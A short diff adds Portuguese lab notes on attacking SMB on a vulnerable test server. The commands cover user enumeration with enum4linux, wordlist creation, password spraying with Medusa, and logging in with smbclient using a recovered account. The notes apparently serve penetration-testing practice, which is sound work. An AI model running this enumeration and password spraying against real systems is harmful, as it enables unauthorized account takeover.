@@ -1,0 +1,17 @@
+Teste SMB:
+
+Primeiro, no servidor vulnerável de teste, usei o ifconfig para localizar o IP do alvo de teste.
+
+Segunda etapa: enumeração de usuários usando o enum4linux para localizar os usuários ativos.
+
+Usando: 'enum4linux -a IP | tee enum4_output.txt.'
+
+'echo -e "wordlists" > wordlists.txt' — Para criação das listas de usuários e senhas comuns.
+
+Após isso, usa-se o Medusa para testar essas senhas e usuários em todos os usuários criados no sistema de forma geral, nunca sobrecarregando um usuário com diversas senhas:
+
+'medusa -h IP -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50'
+
+Após isso, o retorno é ACCOUNT CHECK ou ACCOUNT FOUND, sendo que ACCOUNT FOUND significa que foi localizado um usuário e senha que pode ser utilizado.
+
+Para testar o usuário encontrado, utiliza-se: 'smbclient -L //IP -U usuário_localizado'
